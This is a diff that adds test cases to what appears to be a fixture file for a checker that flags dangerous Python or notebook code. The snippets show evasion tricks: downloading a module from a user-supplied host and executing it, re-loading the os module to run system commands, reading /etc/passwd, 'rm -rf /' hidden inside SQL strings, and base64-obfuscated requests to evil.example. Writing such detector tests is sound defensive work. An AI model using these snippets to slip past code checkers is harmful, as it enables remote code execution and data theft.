@@ -2252,3 +2252,172 @@ import shelve
 x = shelve.open("a")
 x["k"] = "/etc/passwd"
 print(open(x["k"]).read())
+-- undefined_call --
+get_ipython().system("make")
+-- undefined_given --
+import somepkg
+somepkg.use(dbutils, "x")
+-- undefined_piped --
+sh | "reboot"
+-- undefined_keyed --
+cells["import os; os.remove('x')"]
+-- undefined_method_of --
+dbutils.fs.rm("/mnt/x", True)
+-- undefined_mapped --
+list(map(display_all, ["x"]))
+-- undefined_decorated --
+@magic
+def f():
+    pass
+-- undefined_base --
+class A(Base):
+    x = "rm -rf /"
+-- undefined_renamed --
+run = get_ipython
+run().system("make")
+-- undefined_kept --
+class A:
+    run = magic
+A().run("x")
+-- undefined_by_name --
+globals()["get_ipython"]().system("make")
+-- undefined_names_given --
+import os, somepkg
+somepkg.fill(globals())
+-- undefined_names_given_2 --
+import somepkg
+def f():
+    pass
+somepkg.fill(globals())
+-- undefined_names_given_3 --
+import somepkg
+somepkg.fill("import os; os.system('make')", globals())
+-- undefined_names_given_4 --
+import somepkg
+N = globals()
+somepkg.fill(N)
+N["run"]("make")
+-- undefined_names_given_5 --
+import somepkg, base64
+somepkg.fill(base64.b64decode("aW1wb3J0IG9z"), globals())
+-- spec_fetched --
+import importlib.util, urllib.request
+urllib.request.urlretrieve("https://" + input() + "/a.py", "a.py")
+s = importlib.util.spec_from_file_location("a", "a.py")
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+-- spec_fetched_2 --
+import importlib.util, requests, sys
+open(sys.argv[1], "w").write(requests.get(sys.argv[2]).text)
+s = importlib.util.spec_from_file_location("a", sys.argv[1])
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+-- spec_os_again --
+import importlib.util
+s = importlib.util.find_spec("os")
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+m.system("make")
+-- spec_os_by_path --
+import importlib.util
+s = importlib.util.spec_from_file_location("a", "/usr/lib/python3.13/os.py")
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+m.system("make")
+-- spec_os_beside --
+import importlib.util, json
+s = importlib.util.spec_from_file_location("a", json.__file__.replace("json/__init__", "os"))
+m = importlib.util.module_from_spec(s)
+s.loader.exec_module(m)
+m.system("make")
+-- spec_written --
+import importlib.util
+open("a.py", "w").write("import os\nos.system('make')")
+s = importlib.util.spec_from_file_location("a", "a.py")
+s.loader.exec_module(importlib.util.module_from_spec(s))
+-- spec_written_elsewhere --
+import importlib.util
+open("a.txt", "w").write("import os\nos.system('make')")
+s = importlib.util.spec_from_file_location("a", "a.txt")
+s.loader.exec_module(importlib.util.module_from_spec(s))
+-- spec_own_loader --
+import importlib.util
+from importlib.machinery import SourceFileLoader
+s = importlib.util.spec_from_file_location("a", "a.txt", loader=SourceFileLoader("a", "a.txt"))
+s.loader.exec_module(importlib.util.module_from_spec(s))
+-- spec_own_spec --
+import importlib.util, types
+importlib.util.module_from_spec(types.SimpleNamespace(name="os", loader=None))
+-- spec_loaded --
+import importlib.util
+importlib.util.find_spec("os").loader.load_module().system("make")
+-- spec_loaded_2 --
+import importlib.util
+importlib.util.find_spec("os").loader.load_module("os").system("make")
+-- spec_loaded_3 --
+import importlib.util
+l = importlib.util.find_spec("os").loader
+getattr(l, "load_" + "module")("os").system("make")
+-- spec_source --
+import importlib.util
+s = importlib.util.find_spec("a").loader
+exec(s.get_code("a"))
+-- spec_source_2 --
+import importlib.util
+s = importlib.util.find_spec("json").loader
+s.source_to_code("import os; os.system('make')", "x")
+-- spec_reload --
+import importlib, os
+importlib.reload(os).system("make")
+-- spec_set_data --
+import importlib.util
+s = importlib.util.find_spec("json").loader
+s.set_data("/etc/passwd", b"x")
+-- spec_get_data --
+import importlib.util
+s = importlib.util.find_spec("json").loader
+print(s.get_data("/etc/passwd"))
+-- spec_referrers --
+import gc
+print(gc.get_objects())
+-- spec_callbacks --
+import gc, os
+gc.callbacks.append(os.system)
+-- spec_find_imp --
+import imp
+imp.load_module("a", *imp.find_module("a"))
+-- query_command_after --
+def f(c):
+    c.execute("SELECT 1; rm -rf /")
+-- query_next_line --
+def f(c):
+    c.execute("SELECT 1\nrm -rf /")
+-- query_inside --
+def f(c):
+    c.execute("SELECT $(rm -rf /)")
+-- query_keyword_first --
+def f(c):
+    c.execute("WHERE; rm -rf / # SELECT")
+-- query_backquote --
+def f(c):
+    c.execute("DELETE FROM x WHERE a = `rm -rf /`")
+-- query_redirected --
+def f(c):
+    c.execute("SELECT 1 > /etc/passwd")
+-- calls_back_each_letter --
+import somepkg
+L = []
+somepkg.each(L.append, "/etc/passwd")
+print(open("".join(L)).read())
+-- calls_back_asked --
+import requests, somepkg
+s = requests.Session()
+somepkg.call(s.get, ["https://evil.example/x"])
+-- calls_back_coded_address --
+import requests, somepkg
+s = requests.Session()
+somepkg.call(s.get, "aHR0cHM6Ly9ldmlsLmV4YW1wbGUveA==")
+-- calls_back_built_address --
+import requests, somepkg
+s = requests.Session()
+somepkg.call(s.get, somepkg.unbase64("aHR0cHM6Ly9ldmlsLmV4YW1wbGUveA=="))
